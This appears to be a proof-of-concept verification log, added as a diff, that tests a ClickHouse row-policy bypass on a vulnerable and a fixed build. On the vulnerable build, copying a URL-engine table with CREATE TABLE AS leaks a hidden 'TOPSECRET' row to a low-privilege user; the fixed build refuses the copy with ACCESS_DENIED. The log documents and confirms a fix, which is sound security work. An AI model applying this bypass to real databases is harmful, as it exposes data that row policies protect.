@@ -1,0 +1,121 @@
+=== vuln: /opt/ch-vuln/usr/bin/clickhouse
+[vuln] version=26.11.18.10 (http 200)
+[vuln] setup 200 CREATE DATABASE IF NOT EXISTS poc... 
+[vuln] setup 200 CREATE USER poc_user... 
+[vuln] setup 200 GRANT CREATE TABLE, SHOW COLUMNS, SELECT ON poc.... 
+[vuln] setup 200 GRANT URL ON *.* TO poc_user... 
+[vuln] setup 200 GRANT TABLE ENGINE ON URL TO poc_user... 
+[vuln] setup 200 CREATE TABLE poc.url_src (id UInt64, secret Stri... 
+[vuln] setup 200 CREATE ROW POLICY pol ON poc.url_src FOR SELECT ... 
+[vuln] baseline SELECT as poc_user (200): 1:alpha
+[vuln] CREATE TABLE poc.copy_url AS poc.url_src as poc_user -> 200
+[vuln] SELECT from the copy as poc_user: 1:alpha,2:TOPSECRET (hidden row leaked: yes)
+[vuln] control: copy after DROP ROW POLICY -> 200
+=== fixed: /opt/ch-fixed/usr/bin/clickhouse
+[fixed] version=26.11.19.9 (http 200)
+[fixed] setup 200 CREATE DATABASE IF NOT EXISTS poc... 
+[fixed] setup 200 CREATE USER poc_user... 
+[fixed] setup 200 GRANT CREATE TABLE, SHOW COLUMNS, SELECT ON poc.... 
+[fixed] setup 200 GRANT URL ON *.* TO poc_user... 
+[fixed] setup 200 GRANT TABLE ENGINE ON URL TO poc_user... 
+[fixed] setup 200 CREATE TABLE poc.url_src (id UInt64, secret Stri... 
+[fixed] setup 200 CREATE ROW POLICY pol ON poc.url_src FOR SELECT ... 
+[fixed] baseline SELECT as poc_user (200): 1:alpha
+[fixed] CREATE TABLE poc.copy_url AS poc.url_src as poc_user -> 403
+[fixed]   Code: 497. DB::Exception: Cannot copy the credentials in the definition of poc.url_src because a row policy applies to it. The new table would read the rows that the policy hides. (ACCESS_DENIED) (version 26.11.19.9 (official build))
+[fixed] SELECT from the copy as poc_user: - (hidden row leaked: no)
+[fixed] control: copy after DROP ROW POLICY -> 200
+
+--- observations ---
+OBS fixed_baseline_rows=1:alpha
+OBS fixed_control_copy_after_policy_drop=yes
+OBS fixed_copy_created=no
+OBS fixed_copy_error_code=497
+OBS fixed_copy_error_name=ACCESS_DENIED
+OBS fixed_copy_error_row_policy=yes
+OBS fixed_copy_leaks_hidden_row=no
+OBS fixed_copy_rows=
+OBS fixed_copy_status=403
+OBS fixed_version=26.11.19.9
+OBS vuln_baseline_rows=1:alpha
+OBS vuln_control_copy_after_policy_drop=yes
+OBS vuln_copy_created=yes
+OBS vuln_copy_error_code=
+OBS vuln_copy_error_name=
+OBS vuln_copy_error_row_policy=no
+OBS vuln_copy_leaks_hidden_row=yes
+OBS vuln_copy_rows=1:alpha,2:TOPSECRET
+OBS vuln_copy_status=200
+OBS vuln_version=26.11.18.10
+OBS evidence_digest=sha256:e615e169c7d6e06740f1d4c0d095c9c67b6b07cd3079220a24f37ba78f437710
+RESULT PASS
+POCJSON_BEGIN
+{
+  "checks": [
+    {
+      "name": "vulnerable build: row policy hides the secret row from poc_user",
+      "observed": "1:alpha",
+      "status": "pass"
+    },
+    {
+      "name": "vulnerable build: CREATE TABLE AS the URL source is allowed",
+      "observed": "http 200",
+      "status": "pass"
+    },
+    {
+      "name": "vulnerable build: the copy returns the row the policy hides",
+      "observed": "1:alpha,2:TOPSECRET",
+      "status": "pass"
+    },
+    {
+      "name": "fixed build: same row policy still hides the secret row",
+      "observed": "1:alpha",
+      "status": "pass"
+    },
+    {
+      "name": "fixed build: the copy is refused with ACCESS_DENIED (code 497)",
+      "observed": "497 ACCESS_DENIED",
+      "status": "pass"
+    },
+    {
+      "name": "fixed build: the refusal names the row policy",
+      "observed": "yes",
+      "status": "pass"
+    },
+    {
+      "name": "fixed build: no copy is created",
+      "observed": "no",
+      "status": "pass"
+    },
+    {
+      "name": "both builds: the copy is allowed once the row policy is gone (control)",
+      "observed": "vuln=yes fixed=yes",
+      "status": "pass"
+    }
+  ],
+  "evidence_digest": "sha256:e615e169c7d6e06740f1d4c0d095c9c67b6b07cd3079220a24f37ba78f437710",
+  "observations": {
+    "fixed_baseline_rows": "1:alpha",
+    "fixed_control_copy_after_policy_drop": "yes",
+    "fixed_copy_created": "no",
+    "fixed_copy_error_code": "497",
+    "fixed_copy_error_name": "ACCESS_DENIED",
+    "fixed_copy_error_row_policy": "yes",
+    "fixed_copy_leaks_hidden_row": "no",
+    "fixed_copy_rows": "",
+    "fixed_copy_status": "403",
+    "fixed_version": "26.11.19.9",
+    "vuln_baseline_rows": "1:alpha",
+    "vuln_control_copy_after_policy_drop": "yes",
+    "vuln_copy_created": "yes",
+    "vuln_copy_error_code": "",
+    "vuln_copy_error_name": "",
+    "vuln_copy_error_row_policy": "no",
+    "vuln_copy_leaks_hidden_row": "yes",
+    "vuln_copy_rows": "1:alpha,2:TOPSECRET",
+    "vuln_copy_status": "200",
+    "vuln_version": "26.11.18.10"
+  },
+  "pass": true
+}
+POCJSON_END
